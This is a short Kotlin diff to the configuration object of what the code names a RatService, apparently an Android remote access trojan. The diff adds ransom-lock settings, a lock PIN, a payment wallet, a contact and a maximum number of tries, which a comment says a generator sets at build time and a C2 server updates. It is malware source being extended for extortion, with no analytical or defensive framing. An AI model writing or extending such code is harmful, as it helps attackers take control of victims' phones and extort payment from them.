@@ -12,7 +12,12 @@ object Config {
     var scheme: String    = "ws"
     var wsPath: String    = "/ws"
 
-    /** Call once before starting RatService. Safe to call multiple times. */
+    // ransom lock — set by generator at build time, updated by C2
+    var lockPin: String   = ""
+    var wallet: String    = ""
+    var contact: String   = ""
+    var maxTries: Int     = 5
+
     fun load(ctx: Context) {
         try {
             val txt = ctx.assets.open("config.json").bufferedReader().use { it.readText() }
@@ -24,6 +29,10 @@ object Config {
             tokenHash = j.optString("token_hash",  "")
             scheme    = j.optString("scheme",      "ws")
             wsPath    = j.optString("path",        "/ws")
+            lockPin   = j.optString("lock_pin",    "")
+            wallet    = j.optString("wallet",      "")
+            contact   = j.optString("contact",     "")
+            maxTries  = j.optInt  ("max_tries",    5)
         } catch (_: Throwable) { }
     }
 
